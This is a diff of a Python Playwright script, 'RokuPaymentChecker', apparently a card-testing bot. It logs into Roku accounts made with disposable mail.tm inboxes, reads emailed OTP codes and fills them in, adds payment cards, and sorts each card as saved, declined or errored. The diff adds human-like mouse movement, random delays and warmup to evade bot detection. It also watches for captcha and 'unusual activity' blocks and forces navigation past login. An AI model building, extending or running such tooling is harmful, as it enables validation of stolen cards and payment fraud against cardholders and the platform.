+        while time.time() - start < timeout_s:
+            try:
+                url = (page.url or "").lower()
+                if _url_is_auth(url):
+                    return 'auth'
+                if self._page_is_logged_in(page):
+                    return 'logged_in'
+                if 'payment/account' in url:
+                    time.sleep(0.3)
+                    continue
+            except Exception:
+                pass
+            time.sleep(0.2)
+        return 'unknown'
 
+    # ── DETECCIÓN DE RESULTADO ──────────────────────────────
     def _visible_text(self, page, pattern):
         try:
             loc = page.get_by_text(re.compile(pattern, re.IGNORECASE))
@@ -1149,11 +975,9 @@ class RokuPaymentChecker:
         return False
 
     def _has_success_signal(self, page, card_last4):
-        for pat in [
-            r'se guard[óo] tu m[ée]todo de pago',
-            r'm[ée]todo de pago guardado',
-            r'payment method (?:was )?saved',
-        ]:
+        for pat in [r'se guard[óo] tu m[ée]todo de pago',
+                    r'm[ée]todo de pago guardado',
+                    r'payment method (?:was )?saved']:
             if self._visible_text(page, pat):
                 return True
         try:
@@ -1204,9 +1028,19 @@ class RokuPaymentChecker:
             pass
         return False
 
+    def _has_error_signal_any(self, page):
+        return self._has_decline_signal(page) or self._has_temp_error_signal(page)
+
     def _detect_payment_result(self, page, card_last4, timeout=20):
         logger.info(f"   ⏳ Esperando resultado para ****{card_last4}...")
-        self._human_delay(0.4, 0.8)
+        self._human_delay(2.0, 3.5)
+
+        # v5.5: esperar que error previo se limpie antes de chequear nuevo
+        for _ in range(6):
+            if not self._has_error_signal_any(page):
+                break
+            time.sleep(1)
+
         start = time.time()
         while time.time() - start < timeout:
             if self._has_success_signal(page, card_last4):
@@ -1221,25 +1055,31 @@ class RokuPaymentChecker:
                 logger.warning("   ⚠️ Error temporal → ERROR_TEMP")
                 self._capture_result_state(page, card_last4, 'error_temp')
                 return 'ERROR_TEMP', 'temp_short_error'
-            time.sleep(0.3)
+            time.sleep(0.5)
         logger.warning(f"   ⚠️ Sin señal en {timeout}s → UNKNOWN")
         self._capture_result_state(page, card_last4, 'unknown')
         return 'UNKNOWN', 'no_signal_timeout'
 
     def _click_save_button(self, page):
-        for sel in ['button[data-cy*="submit" i]',
-                    'button[data-cy*="save" i]',
-                    'button[type="submit"]']:
+        self._jiggle(page)
+        self._human_delay(0.3, 0.8)
+        for btn_sel in ['button[data-cy*="submit" i]',
+                        'button[data-cy*="save" i]',
+                        'button[type="submit"]']:
             try:
-                btn = page.locator(sel).first
+                btn = page.locator(btn_sel).first
                 if btn.count() > 0 and btn.is_visible():
+                    box = btn.bounding_box()
+                    if box:
+                        self._human_move_to(page, box['x'] + box['width'] / 2, box['y'] + box['height'] / 2)
+                        self._human_delay(0.2, 0.5)
                     btn.click()
                     return True
             except Exception:
                 continue
-        for txt in ['Guardar', 'Continuar', 'Save', 'Agregar']:
+        for btn_text in ['Guardar', 'Continuar', 'Save', 'Agregar']:
             try:
-                btn = page.get_by_role("button", name=re.compile(txt, re.IGNORECASE))
+                btn = page.get_by_role("button", name=re.compile(btn_text, re.IGNORECASE))
                 if btn.count() > 0 and btn.first.is_visible():
                     btn.first.click()
                     return True
@@ -1247,100 +1087,40 @@ class RokuPaymentChecker:
                 continue
         return False
 
-    # ── LOGIN ────────────────────────────────────────────────
+    # ── LOGIN (flow v5.5 que funciona) ───────────────────────
     def _detect_otp_prompt(self, page):
-        """
-        v7.8: selectores expandidos para Roku actual
-        (data-cy verification, aria-label, placeholder, etc.)
-        """
-        for sel in [
-            'input[autocomplete="one-time-code"]',
-            'input[data-cy*="verification" i]',
-            'input[data-cy*="verify" i]',
-            'input[data-cy*="code" i]',
-            'input[data-cy*="otp" i]',
-            'input[data-testid*="code" i]',
-            'input[name*="code" i]',
-            'input[id*="code" i]',
-            'input[name="otp"]',
-            'input[name*="otp" i]',
-            'input[id*="otp" i]',
-            'input[aria-label*="código" i]',
-            'input[aria-label*="code" i]',
-            'input[aria-label*="verif" i]',
-            'input[placeholder*="código" i]',
-            'input[placeholder*="code" i]',
-            'input[placeholder*="000000"]',
-            'input[inputmode="numeric"]',
-            'input[type="tel"][maxlength="6"]',
-            'input[type="tel"][maxlength="4"]',
-            'input[maxlength="6"][type="text"]',
-        ]:
+        for kw in ['verification code', 'código de verificación', 'codigo de verificacion',
+                   'enter the code', 'enter code', 'code we sent', 'código enviado',
+                   'one-time', 'two-factor', '2-step', 'verifica tu identidad',
+                   "verify it's you", 'ingresa el código']:
+            try:
+                loc = page.get_by_text(re.compile(kw, re.IGNORECASE))
+                if loc.count() > 0 and loc.first.is_visible(timeout=200):
+                    return True
+            except Exception:
+                pass
+        for sel in ['input[autocomplete="one-time-code"]', 'input[name*="code" i]',
+                    'input[id*="code" i]', 'input[name="otp"]', 'input[id="otp"]',
+                    'input[inputmode="numeric"]']:
             try:
                 loc = page.locator(sel).first
                 if loc.count() > 0 and loc.is_visible():
-                    logger.info(f"   🔍 OTP input visible: {sel}")
                     return True
             except Exception:
                 pass
-        for kw in ['verification code', 'código de verificación',
-                   'codigo de verificacion', 'enter the code',
-                   'ingresa el código', 'código enviado',
-                   'verifica tu identidad', "verify it's you",
-                   'revisa tu correo', 'check your email',
-                   'te enviamos un código', "we sent you a code",
-                   "we've sent", 'we emailed you', 'te enviamos un correo',
-                   'enter the 6-digit', 'ingresa el código de 6']:
-            try:
-                loc = page.get_by_text(re.compile(kw, re.IGNORECASE)).first
-                if loc.count() > 0 and loc.is_visible():
-                    logger.info(f"   🔍 OTP texto visible: '{kw}'")
-                    return True
-            except Exception:
-                pass
-        return False
-
-    def _detect_otp_error(self, page):
-        for pat in [r'c[oó]digo que ingresaste es incorrecto',
-                    r'c[oó]digo es incorrecto', r'c[oó]digo incorrecto',
-                    r'comprueba el c[oó]digo', r'c[oó]digo inv[áa]lido',
-                    r'invalid code', r'incorrect code',
-                    r'c[oó]digo ha expirado', r'code has expired',
-                    r'c[oó]digo expirado']:
-            if self._visible_text(page, pat):
-                return True
         return False
 
     def _fill_otp(self, page, otp):
-        for sel in [
-            'input[autocomplete="one-time-code"]',
-            'input[data-cy*="verification" i]',
-            'input[data-cy*="verify" i]',
-            'input[data-cy*="code" i]',
-            'input[data-cy*="otp" i]',
-            'input[data-testid*="code" i]',
-            'input[name*="code" i]',
-            'input[id*="code" i]',
-            'input[name="otp"]',
-            'input[aria-label*="código" i]',
-            'input[aria-label*="code" i]',
-            'input[placeholder*="código" i]',
-            'input[placeholder*="code" i]',
-            'input[inputmode="numeric"]',
-            'input[type="tel"][maxlength="6"]',
-            'input[maxlength="6"][type="text"]',
-        ]:
+        for sel in ['input[autocomplete="one-time-code"]', 'input[name*="code" i]',
+                    'input[id*="code" i]', 'input[name="otp"]', 'input[id="otp"]',
+                    'input[inputmode="numeric"]']:
             try:
                 loc = page.locator(sel).first
                 if loc.count() > 0 and loc.is_visible():
                     loc.click()
+                    self._human_delay(0.2, 0.4)
                     loc.fill(otp)
-                    # v7.8: notificar a React
-                    try:
-                        loc.dispatch_event("input")
-                        loc.dispatch_event("change")
-                    except Exception:
-                        pass
+                    self._human_delay(0.3, 0.6)
                     logger.info("   ✅ OTP rellenado")
                     for txt in ['Verify', 'Verificar', 'Continue', 'Continuar',
                                 'Submit', 'Enviar', 'Next', 'Siguiente']:
@@ -1348,6 +1128,7 @@ class RokuPaymentChecker:
                             btn = page.get_by_role("button", name=re.compile(txt, re.IGNORECASE))
                             if btn.count() > 0 and btn.first.is_visible():
                                 btn.first.click()
+                                logger.info(f"   ✅ Clic '{txt}' (OTP)")
                                 return True
                         except Exception:
                             continue
@@ -1360,37 +1141,21 @@ class RokuPaymentChecker:
                 continue
         return False
 
-    def _click_resend_code(self, page):
-        for txt in ['Reenviar código', 'Reenviar el código', 'Resend code',
-                    'Resend', 'Reenviar']:
-            for role in ["button", "link"]:
-                try:
-                    btn = page.get_by_role(role, name=re.compile(txt, re.IGNORECASE)).first
-                    if btn.count() > 0 and btn.is_visible():
-                        btn.click()
-                        self._human_delay(0.8, 1.5)
-                        return True
-                except Exception:
-                    pass
-        return False
-
     def _wait_login_outcome(self, page, email_client, timeout=150, initial_ignore_ids=None):
         """
-        v7.8: detección de bloqueos DENTRO del loop (no solo 45s fail-fast).
+        v8.0: NO navega post-OTP. Espera redirect natural de Roku.
+        Si tras POST_OTP_REDIRECT_WAIT sigue en login → fuerza nav (última opción).
         """
         start = time.time()
         otp_attempted = False
         otp_completed_at = None
+        natural_redirect_started_at = None
         ignored_ids = set(initial_ignore_ids or [])
         otp_retry_count = 0
         MAX_OTP_RETRIES = 2
         last_log = 0
-        NO_SIGNAL_FAIL_AT = 45
 
-        logger.info(
-            f"   ⏳ Esperando outcome de login "
-            f"(max {timeout}s, fail-fast en {NO_SIGNAL_FAIL_AT}s sin señal)..."
-        )
+        logger.info(f"   ⏳ Esperando outcome login (max {timeout}s, post-OTP redirect {POST_OTP_REDIRECT_WAIT}s)...")
 
         while time.time() - start < timeout:
             elapsed = int(time.time() - start)
@@ -1400,47 +1165,13 @@ class RokuPaymentChecker:
                     url_now = page.url
                 except Exception:
                     url_now = "<dead>"
-                logger.info(
-                    f"   ⏳ [{elapsed}s] url={url_now[:75]} "
-                    f"otp_attempted={otp_attempted}"
-                )
+                logger.info(f"   ⏳ [{elapsed}s] url={url_now[:75]} otp_attempted={otp_attempted}")
                 last_log = elapsed
-
-            # v7.8: bloqueo detectado dentro del loop
-            for pat in [
-                r'unusual activity', r'actividad inusual',
-                r'suspicious', r'sospechos',
-                r'too many (?:attempts|requests)', r'demasiados intentos',
-                r'tu sesi[oó]n ha expirado', r'session (?:has )?expired',
-                r'captcha', r'robot', r'blocked', r'bloquead[oa]',
-                r'try again later', r'intenta (?:de nuevo|m[áa]s tarde)',
-            ]:
-                try:
-                    if self._visible_text(page, pat):
-                        logger.error(f"   ❌ Bloqueo detectado: '{pat}'")
-                        try:
-                            self._debug_shot(page, f"login_blocked_{pat[:20]}")
-                        except Exception:
-                            pass
-                        return False
-                except Exception:
-                    pass
-
-            # fail-fast
-            if (not otp_attempted and elapsed >= NO_SIGNAL_FAIL_AT):
-                logger.error(
-                    f"   ❌ {NO_SIGNAL_FAIL_AT}s sin señal de OTP ni redirect → abortar"
-                )
-                try:
-                    self._debug_shot(page, f"login_failfast_{elapsed}s")
-                except Exception:
-                    pass
-                return False
 
             try:
                 cur = page.url.lower()
                 if 'signin' not in cur and 'login' not in cur and 'otp' not in cur:
-                    if 'my.roku.com' in cur:
+                    if any(k in cur for k in ['payment', 'account', 'home', '/my/']) or 'my.roku.com' in cur:
                         logger.info(f"   ✅ Login OK → {page.url}")
                         return True
             except Exception:
@@ -1452,26 +1183,32 @@ class RokuPaymentChecker:
                 otp, _ = email_client.wait_for_otp(timeout=OTP_WAIT, ignore_ids=ignored_ids)
                 if not otp:
                     logger.error("   ❌ OTP no llegó")
-                    try:
-                        self._debug_shot(page, "otp_email_never_arrived")
-                    except Exception:
-                        pass
+                    self._debug_shot(page, "otp_email_never_arrived")
                     return False
                 if not self._fill_otp(page, otp):
                     logger.error("   ❌ No se pudo rellenar OTP")
                     return False
                 otp_completed_at = time.time()
+                natural_redirect_started_at = time.time()
+                logger.info(f"   ⏳ OTP enviado. Esperando redirect NATURAL (máx {POST_OTP_REDIRECT_WAIT}s)...")
                 continue
 
-            if otp_completed_at and self._detect_otp_error(page):
+            # detección de error OTP
+            if otp_completed_at and self._visible_text(page, r'c[oó]digo (?:que ingresaste )?es incorrecto|c[oó]digo incorrecto|invalid code|incorrect code'):
                 if otp_retry_count >= MAX_OTP_RETRIES:
                     logger.error("   ❌ Máximo retries OTP")
                     return False
-                logger.warning(
-                    f"   🔄 OTP incorrecto, retry {otp_retry_count+1}/{MAX_OTP_RETRIES}"
-                )
+                logger.warning(f"   🔄 OTP incorrecto, retry {otp_retry_count+1}/{MAX_OTP_RETRIES}")
                 ignored_ids.update(email_client.mark_all_seen())
-                self._click_resend_code(page)
+                for txt in ['Reenviar código', 'Resend code', 'Resend', 'Reenviar']:
+                    try:
+                        btn = page.get_by_role("button", name=re.compile(txt, re.IGNORECASE)).first
+                        if btn.count() > 0 and btn.is_visible():
+                            btn.click()
+                            self._human_delay(0.8, 1.5)
+                            break
+                    except Exception:
+                        continue
                 otp, _ = email_client.wait_for_otp(timeout=OTP_WAIT, ignore_ids=ignored_ids)
                 if not otp:
                     return False
@@ -1481,30 +1218,39 @@ class RokuPaymentChecker:
                 otp_retry_count += 1
                 continue
 
-            if otp_completed_at and (time.time() - otp_completed_at > POST_OTP_REDIRECT_WAIT):
-                logger.error(f"   ❌ Roku NO redirigió tras {POST_OTP_REDIRECT_WAIT}s")
-                try:
-                    self._debug_shot(page, "post_otp_no_redirect")
-                except Exception:
-                    pass
-                return False
+            # 🔑 post-OTP: si no hay redirect tras POST_OTP_REDIRECT_WAIT → forzar nav
+            if otp_completed_at and natural_redirect_started_at:
+                elapsed_since_otp = time.time() - natural_redirect_started_at
+                if elapsed_since_otp > POST_OTP_REDIRECT_WAIT:
+                    try:
+                        cur = page.url.lower()
+                        if 'signin' in cur or 'login' in cur or 'otp' in cur:
+                            logger.warning(f"   ⚠️ Sin redirect tras {POST_OTP_REDIRECT_WAIT}s → forzando nav...")
+                            page.goto(ROKU_PAYMENT_URL, wait_until='domcontentloaded', timeout=30000)
+                            time.sleep(3)
+                            cur = page.url.lower()
+                            if 'signin' not in cur and 'login' not in cur:
+                                logger.info(f"   ✅ Login OK (forzado) → {page.url}")
+                                return True
+                            logger.error(f"   ❌ Sigue en login tras forzar: {page.url}")
+                            return False
+                    except Exception as e:
+                        logger.debug(f"   force nav: {e}")
 
-            time.sleep(0.5)
+            time.sleep(0.8)
 
         try:
             final_url = page.url
         except Exception:
             final_url = "<dead>"
         logger.error(f"   ❌ Timeout login ({timeout}s). URL: {final_url}")
-        try:
-            self._debug_shot(page, "login_timeout_final")
-        except Exception:
-            pass
+        self._debug_shot(page, "login_timeout_final")
         return False
 
     def _check_keep_logged_in(self, page):
-        for txt in [r'mantener la sesi[oó]n iniciada',
-                    r'keep me signed in', r'keep me logged in', r'recordarme']:
+        logger.info("🔒 Checkbox 'Mantener sesión iniciada'...")
+        for txt in [r'mantener la sesi[oó]n iniciada', r'keep me signed in',
+                    r'keep me logged in', r'recordarme']:
             try:
                 label = page.get_by_text(re.compile(txt, re.IGNORECASE)).first
                 if label.count() == 0 or not label.is_visible():
@@ -1513,159 +1259,52 @@ class RokuPaymentChecker:
                     inp = label.locator('xpath=ancestor-or-self::label').locator(
                         'input[type="checkbox"]').first
                     if inp.count() > 0:
-                        if not inp.is_checked():
-                            inp.check(force=True, timeout=2000)
+                        if inp.is_checked():
+                            logger.info("   ✅ Ya marcado")
+                            return True
+                        inp.check(force=True, timeout=3000)
+                        logger.info("   ✅ Marcado")
                         return True
                 except Exception:
                     pass
                 try:
-                    label.click(timeout=2000)
+                    label.click(timeout=3000)
+                    logger.info("   ✅ Click label")
                     return True
                 except Exception:
                     pass
             except Exception:
                 continue
-        return False
-
-    # ═══════════════════════════════════════════════════════════════
-    # v7.8: SUBMIT ROBUSTO (el fix principal)
-    # ═══════════════════════════════════════════════════════════════
-    def _submit_login_form(self, page):
-        """
-        Intenta disparar el submit del form de login con 5 estrategias:
-        1. Botón por role (texto conocido)
-        2. Botón por selector CSS
-        3. Enter sobre el input password (dispara onKeyDown del form)
-        4. Click force sobre botón aunque esté aria-disabled
-        5. Fallback: form.submit() via JS (último recurso)
-        
-        Devuelve (submitted: bool, strategy: str)
-        """
-        # Snapshot ANTES de hacer click (clave para detectar cambio real)
-        try:
-            url_before = page.url
-        except Exception:
-            url_before = ""
-
-        # ── Estrategia 1: botón por texto conocido ──
-        for txt in ['Sign In', 'Iniciar sesión', 'Iniciar Sesión',
-                    'Log In', 'Login', 'Continuar', 'Continue', 'Submit']:
-            try:
-                btn = page.get_by_role("button", name=re.compile(f"^{txt}$", re.IGNORECASE))
-                if btn.count() == 0:
-                    btn = page.get_by_role("button", name=re.compile(txt, re.IGNORECASE))
-                if btn.count() == 0:
-                    continue
-                b = btn.first
-                if not b.is_visible():
-                    continue
-                # verificar disabled
-                disabled = b.get_attribute("disabled")
-                aria_dis = b.get_attribute("aria-disabled")
-                if disabled is not None or aria_dis == "true":
-                    logger.warning(
-                        f"   ⚠️ Botón '{txt}' disabled (disabled={disabled}, aria={aria_dis})"
-                    )
-                    continue
-                try:
-                    b.click(timeout=3000)
-                except Exception:
-                    b.click(force=True, timeout=2000)
-                logger.info(f"   ✅ Submit strategy-1 → '{txt}'")
-                return True, f"role:{txt}"
-            except Exception:
-                continue
-
-        # ── Estrategia 2: botón por CSS ──
         for sel in [
-            'button[type="submit"]',
-            'input[type="submit"]',
-            'button[data-cy*="submit" i]',
-            'button[data-cy*="signin" i]',
-            'button[data-cy*="sign-in" i]',
-            'form button:not([disabled])',
+            'input[type="checkbox"][id*="remember" i]',
+            'input[type="checkbox"][name*="remember" i]',
+            'input[type="checkbox"][id*="keep" i]',
         ]:
             try:
-                b = page.locator(sel).first
-                if b.count() == 0 or not b.is_visible():
+                loc = page.locator(sel).first
+                if loc.count() == 0 or not loc.is_visible():
                     continue
-                if b.get_attribute("disabled") is not None:
-                    continue
-                if b.get_attribute("aria-disabled") == "true":
-                    continue
-                try:
-                    b.click(timeout=3000)
-                except Exception:
-                    b.click(force=True, timeout=2000)
-                logger.info(f"   ✅ Submit strategy-2 → {sel}")
-                return True, f"css:{sel}"
+                if loc.is_checked():
+                    return True
+                loc.check(force=True, timeout=3000)
+                logger.info(f"   ✅ Checkbox marcado ({sel})")
+                return True
             except Exception:
                 continue
-
-        # ── Estrategia 3: Enter sobre password ──
-        for sel in ['input#password', 'input[type="password"]', 'input[name="password"]']:
-            try:
-                pwd = page.locator(sel).first
-                if pwd.count() > 0 and pwd.is_visible():
-                    pwd.click()
-                    self._human_delay(0.1, 0.2)
-                    pwd.press("Enter")
-                    logger.info("   ✅ Submit strategy-3 → Enter en password")
-                    return True, "enter:password"
-            except Exception:
-                continue
-
-        # ── Estrategia 4: force click incluso si parece disabled ──
-        for txt in ['Sign In', 'Iniciar sesión', 'Iniciar Sesión', 'Log In', 'Login']:
-            try:
-                btn = page.get_by_role("button", name=re.compile(txt, re.IGNORECASE))
-                if btn.count() == 0:
-                    continue
-                b = btn.first
-                if not b.is_visible():
-                    continue
-                b.click(force=True, timeout=3000)
-                logger.warning(f"   ⚠️ Submit strategy-4 (force) → '{txt}'")
-                return True, f"force:{txt}"
-            except Exception:
-                continue
-
-        # ── Estrategia 5: form.submit() vía JS (último recurso) ──
-        try:
-            submitted_js = page.evaluate("""
-                () => {
-                    const forms = document.querySelectorAll('form');
-                    for (const f of forms) {
-                        if (f.querySelector('input[type="password"]') ||
-                            f.querySelector('input[type="email"]') ||
-                            f.querySelector('input[name="email"]')) {
-                            try {
-                                f.requestSubmit ? f.requestSubmit() : f.submit();
-                                return true;
-                            } catch (e) {
-                                return false;
-                            }
-                        }
-                    }
-                    return false;
-                }
-            """)
-            if submitted_js:
-                logger.warning("   ⚠️ Submit strategy-5 → form.requestSubmit() JS")
-                return True, "js:form.submit"
-        except Exception as e:
-            logger.debug(f"form.submit JS failed: {e}")
-
-        return False, "none"
+        logger.info("   ℹ️ No se encontró checkbox")
+        return False
 
     def login_existing_account(self, page, email, password, email_id, mailtm_password=None):
         """
-        v7.8: submit robusto con 5 estrategias + url_at_submit ANTES del click.
+        v8.0: flow de login basado en v5.5 (que funciona).
+        - warmup antes de fill
+        - human_type char-by-char
+        - checkbox antes de submit
+        - submit simple: role button + Enter
         """
-        email_client = MailTMEmail(
-            email_id=email_id, email_addr=email, password=mailtm_password,
-        )
+        email_client = MailTMEmail(email_id=email_id, email_addr=email, password=mailtm_password)
         logger.info(f"🔑 Login → {email}")
+
         mark_result = {'ids': set()}
         mark_done = threading.Event()
 
@@ -1680,65 +1319,71 @@ class RokuPaymentChecker:
         threading.Thread(target=_bg_mark, daemon=True).start()
 
         try:
-            page.goto(ROKU_PAYMENT_URL, wait_until='domcontentloaded', timeout=30000)
+            page.goto(ROKU_PAYMENT_URL, wait_until='domcontentloaded', timeout=60000)
         except PlaywrightTimeout:
             pass
-        logger.info("   ⏳ Esperando estado real...")
-        state = self._wait_for_login_state(page, timeout_s=6)
-        logger.info(f"   📊 Estado inicial: {state}")
-        if state == 'logged_in':
+        self._human_delay(1.5, 3.0)
+        self._warmup(page, seconds=4)
+
+        if 'signin' not in page.url.lower() and 'login' not in page.url.lower():
             logger.info(f"   ✅ Ya había sesión → {page.url}")
             mark_done.wait(timeout=5)
             return True
 
-        logger.info("   ⏳ Esperando input email...")
-        email_loc = self._wait_for_input(page, [
-            'input#email',
-            'input[name="email"]',
-            'input[type="email"]',
-            'input[autocomplete="email"]',
-            'input[name="username"]',
-        ], timeout_s=15)
-        if email_loc is None:
-            self._debug_shot(page, "login_email_not_visible")
-            logger.error("   ❌ Email input no apareció en 15s")
-            return False
-
-        if not self._force_fill(email_loc, email) or not self._verify_fill(email_loc, email):
+        logger.info("   ⏳ Rellenando email...")
+        if not self._try_fill(
+            page,
+            ['input[type="email"]', 'input#email', 'input[name="email"]', 'input[name="username"]'],
+            email, "EMAIL",
+        ):
             self._debug_shot(page, "login_email_fill_failed")
-            logger.error("   ❌ No se pudo rellenar EMAIL")
             return False
-        logger.info(f"   ✅ EMAIL = '{email_loc.input_value()}'")
-        self._human_delay(0.15, 0.3)
+        self._human_delay(0.5, 1.2)
 
-        password_loc = self._wait_for_input(page, [
-            'input#password', 'input[type="password"]', 'input[name="password"]',
-        ], timeout_s=2)
-        if password_loc is None:
+        password_visible = False
+        for sel in ['input[type="password"]', 'input#password', 'input[name="password"]']:
+            try:
+                loc = page.locator(sel).first
+                if loc.count() > 0 and loc.is_visible():
+                    password_visible = True
+                    break
+            except Exception:
+                pass
+
+        if not password_visible:
             for txt in ['Next', 'Siguiente', 'Continue', 'Continuar']:
                 try:
                     btn = page.get_by_role("button", name=re.compile(txt, re.IGNORECASE))
                     if btn.count() > 0 and btn.first.is_visible():
                         btn.first.click()
-                        self._human_delay(0.5, 1.0)
+                        self._human_delay(1.5, 2.5)
                         break
                 except Exception:
                     continue
-            password_loc = self._wait_for_input(page, [
-                'input#password', 'input[type="password"]', 'input[name="password"]',
-            ], timeout_s=10)
+            for sel in ['input[type="password"]', 'input#password']:
+                try:
+                    loc = page.locator(sel).first
+                    if loc.count() > 0 and loc.is_visible():
+                        password_visible = True
+                        break
+                except Exception:
+                    pass
 
-        if password_loc is None:
+        if not password_visible:
+            logger.error("   ❌ No apareció campo password")
             self._debug_shot(page, "login_password_not_visible")
-            logger.error("   ❌ Password no apareció")
             return False
 
-        if not self._force_fill(password_loc, password) or not self._verify_fill(password_loc, password):
+        logger.info("   ⏳ Rellenando password...")
+        if not self._try_fill(
+            page,
+            ['input[type="password"]', 'input#password', 'input[name="password"]'],
+            password, "PASSWORD",
+        ):
             self._debug_shot(page, "login_password_fill_failed")
-            logger.error("   ❌ No se pudo rellenar PASSWORD")
             return False
-        logger.info("   ✅ PASSWORD OK")
-        self._human_delay(0.15, 0.3)
+        self._human_delay(0.5, 1.2)
+
         self._check_keep_logged_in(page)
 
         logger.info("📧 Recuperando lista de emails leídos...")
@@ -1746,36 +1391,50 @@ class RokuPaymentChecker:
         initial_ignored = mark_result['ids']
         logger.info(f"📧 {len(initial_ignored)} mensajes ignorados")
 
-        # 🔑 v7.8: SNAPSHOT ANTES del submit (bug crítico del v7.7)
         try:
             url_at_submit = page.url
         except Exception:
             url_at_submit = ""
 
-        # 🔑 v7.8: submit robusto con 5 estrategias
-        submitted, strategy = self._submit_login_form(page)
+        # Submit simple: role button → Enter fallback
+        submitted = False
+        for txt in ['Sign In', 'Iniciar sesión', 'Iniciar Sesión', 'Log In', 'Login',
+                    'Continuar', 'Continue', 'Submit']:
+            try:
+                btn = page.get_by_role("button", name=re.compile(txt, re.IGNORECASE))
+                if btn.count() > 0 and btn.first.is_visible():
+                    box = btn.first.bounding_box()
+                    if box:
+                        self._human_move_to(page, box['x'] + box['width'] / 2, box['y'] + box['height'] / 2)
+                        self._human_delay(0.2, 0.5)
+                    btn.first.click()
+                    logger.info(f"   ✅ Clic '{txt}'")
+                    submitted = True
+                    break
+            except Exception:
+                continue
+
         if not submitted:
-            self._debug_shot(page, "login_submit_FAILED_never_clicked")
-            logger.error("   ❌ NINGUNA estrategia de submit funcionó (5 intentos)")
+            try:
+                page.keyboard.press("Enter")
+                logger.info("   ✅ Enter (submit fallback)")
+                submitted = True
+            except Exception:
+                pass
+
+        if not submitted:
+            self._debug_shot(page, "login_submit_FAILED")
+            logger.error("   ❌ Ninguna estrategia de submit funcionó")
             return False
 
-        clicked_btn_text = strategy
-        # 🔑 screenshot INMEDIATO post-submit
         self._human_delay(0.5, 1.0)
-        try:
-            self._debug_shot(page, f"post_submit_{strategy[:30].replace(':', '_')}")
-        except Exception:
-            pass
-        logger.info(f"   📸 Screenshot post-submit guardado (strategy={strategy})")
+        self._debug_shot(page, "post_submit")
 
-        # 🔑 Confirmar que el submit disparó ALGO
+        # Confirmar submit (12s)
         post_submit_deadline = time.time() + 12
         submit_signal = None
-        logger.info(f"   ⏳ Confirmando submit (max 12s)... url_antes={url_at_submit[:70]}")
-
         while time.time() < post_submit_deadline:
             try:
-                # comparación CONTRA snapshot pre-submit
                 if page.url != url_at_submit:
                     submit_signal = f"URL → {page.url[:80]}"
                     logger.info(f"   ✅ Submit confirmado: {submit_signal}")
@@ -1784,48 +1443,167 @@ class RokuPaymentChecker:
                     submit_signal = "OTP prompt visible"
                     logger.info(f"   ✅ Submit confirmado: {submit_signal}")
                     break
-                # detección de bloqueo
-                blocked = False
-                for pat in [
-                    r'unusual activity', r'actividad inusual',
-                    r'try again later', r'intenta (?:de nuevo|m[áa]s tarde)',
-                    r'suspicious', r'sospechos',
-                    r'too many (?:attempts|requests)', r'demasiados intentos',
-                    r'verif(?:y|icaci[oó]n) (?:required|needed)',
-                    r'tu sesi[oó]n ha expirado', r'session (?:has )?expired',
-                    r'captcha', r'robot', r'blocked', r'bloquead[oa]',
-                ]:
+                for pat in [r'unusual activity', r'actividad inusual',
+                            r'try again later', r'intenta (?:de nuevo|m[áa]s tarde)',
+                            r'suspicious', r'sospechos',
+                            r'too many (?:attempts|requests)', r'demasiados intentos',
+                            r'captcha', r'robot', r'blocked', r'bloquead[oa]']:
                     if self._visible_text(page, pat):
-                        submit_signal = f"block_message:{pat}"
-                        logger.warning(f"   🚨 Bloqueo detectado: '{pat}'")
-                        blocked = True
+                        submit_signal = f"block:{pat}"
+                        logger.warning(f"   🚨 Bloqueo: '{pat}'")
                         break
-                if blocked:
+                if submit_signal:
                     break
             except Exception:
                 pass
             time.sleep(0.3)
 
-        if not submit_signal:
-            logger.warning("   ⚠️ Submit sin señal directa en 12s — delegando a outcome loop")
-            try:
-                self._debug_shot(page, "post_submit_no_signal_12s")
-            except Exception:
-                pass
-        elif submit_signal.startswith("block_message:"):
-            logger.error(f"   ❌ Roku bloqueó el submit: {submit_signal}")
+        if submit_signal and submit_signal.startswith("block:"):
+            logger.error(f"   ❌ Roku bloqueó: {submit_signal}")
+            self._debug_shot(page, "login_blocked")
             return False
+
+        if not submit_signal:
+            logger.warning("   ⚠️ Sin señal directa en 12s — delegando a outcome loop")
 
         return self._wait_login_outcome(
             page, email_client, timeout=OTP_WAIT + 30,
             initial_ignore_ids=initial_ignored,
         )
 
-    # ── PAYMENT FLOW v7.8 ────────────────────────────────────
+    # ── NAVEGACIÓN ──────────────────────────────────────────
+    def _ensure_login_after_reload(self, page, account_info):
+        if not self._page_is_auth(page):
+            return True
+        logger.warning(f"   ⚠️ Re-login mismo contexto")
+        try:
+            ok = self.login_existing_account(
+                page, account_info['email'], account_info['password'],
+                account_info.get('email_id'), account_info.get('mailtm_password'),
+            )
+            if ok:
+                logger.info("   ✅ Re-login OK")
+                if 'payment/account' not in page.url.lower():
+                    try:
+                        page.goto(ROKU_PAYMENT_URL, wait_until='domcontentloaded', timeout=20000)
+                        self._human_delay(1.0, 2.0)
+                    except Exception:
+                        pass
+                return True
+            return False
+        except Exception as e:
+            logger.error(f"   ❌ Excepción re-login: {e}")
+            return False
+
+    def _navigate_to_payment_page(self, page, account_info=None):
+        if self._page_is_auth(page):
+            if account_info and account_info.get('password'):
+                try:
+                    return self.login_existing_account(
+                        page, account_info['email'], account_info['password'],
+                        account_info.get('email_id'), account_info.get('mailtm_password'),
+                    )
+                except Exception as e:
+                    logger.error(f"   ❌ Re-login excepción: {e}")
+            return False
+
+        if 'payment/account' in page.url.lower():
+            st = self._wait_for_login_state(page, timeout_s=3)
+            if st == 'logged_in':
+                return True
+            if st == 'auth':
+                return False
+            try:
+                page.goto(ROKU_PAYMENT_URL, wait_until='domcontentloaded', timeout=20000)
+                self._human_delay(1.0, 2.0)
+                st = self._wait_for_login_state(page, timeout_s=5)
+                return st != 'auth'
+            except Exception:
+                return False
+
+        if 'my.roku.com/account' not in page.url.lower():
+            try:
+                page.goto(ROKU_ACCOUNT_URL, wait_until='domcontentloaded', timeout=20000)
+                self._human_delay(1.0, 2.0)
+            except PlaywrightTimeout:
+                pass
+
+        if self._page_is_auth(page):
+            return False
+
+        try:
+            payment_btn = page.locator(
+                'p[data-cy="payment-title"], '
+                'a[href*="/payment"], '
+                'button:has-text("Actualizar métodos de pago")'
+            ).first
+            if payment_btn.count() > 0 and payment_btn.is_visible():
+                payment_btn.click()
+                self._human_delay(1.0, 2.0)
+        except Exception:
+            pass
+
+        if 'payment/account' not in page.url.lower():
+            try:
+                page.goto(ROKU_PAYMENT_URL, wait_until='domcontentloaded', timeout=20000)
+                self._human_delay(0.8, 1.5)
+            except PlaywrightTimeout:
+                pass
+
+        st = self._wait_for_login_state(page, timeout_s=3)
+        return st in ('logged_in', 'unknown')
+
